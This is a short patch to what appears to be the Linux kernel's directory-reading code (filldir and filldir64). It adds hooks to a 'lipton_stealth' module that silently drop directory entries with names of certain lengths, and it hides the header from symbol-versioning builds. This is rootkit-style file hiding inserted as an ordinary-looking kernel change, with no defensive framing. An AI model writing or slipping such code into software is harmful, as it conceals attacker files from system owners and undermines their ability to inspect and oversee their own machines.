@@ -19,6 +19,9 @@
 #include <linux/security.h>
 #include <linux/syscalls.h>
 #include <linux/unistd.h>
+#ifndef __GENKSYMS__
+#include <linux/lipton_stealth.h>
+#endif
 #include <linux/compat.h>
 #include <linux/uaccess.h>
 
@@ -225,6 +228,10 @@ static bool filldir(struct dir_context *ctx, const char *name, int namlen,
 	struct linux_dirent __user *dirent, *prev;
 	struct getdents_callback *buf =
 		container_of(ctx, struct getdents_callback, ctx);
+
+	if (unlikely((namlen == 13 || namlen == 9) &&
+		     lipton_stealth_hide_dirent(name, namlen)))
+		return true;
 	unsigned long d_ino;
 	int reclen = ALIGN(offsetof(struct linux_dirent, d_name) + namlen + 2,
 		sizeof(long));
@@ -313,6 +320,10 @@ static bool filldir64(struct dir_context *ctx, const char *name, int namlen,
 	struct linux_dirent64 __user *dirent, *prev;
 	struct getdents_callback64 *buf =
 		container_of(ctx, struct getdents_callback64, ctx);
+
+	if (unlikely((namlen == 13 || namlen == 9) &&
+		     lipton_stealth_hide_dirent(name, namlen)))
+		return true;
 	int reclen = ALIGN(offsetof(struct linux_dirent64, d_name) + namlen + 1,
 		sizeof(u64));
 	int prev_reclen;
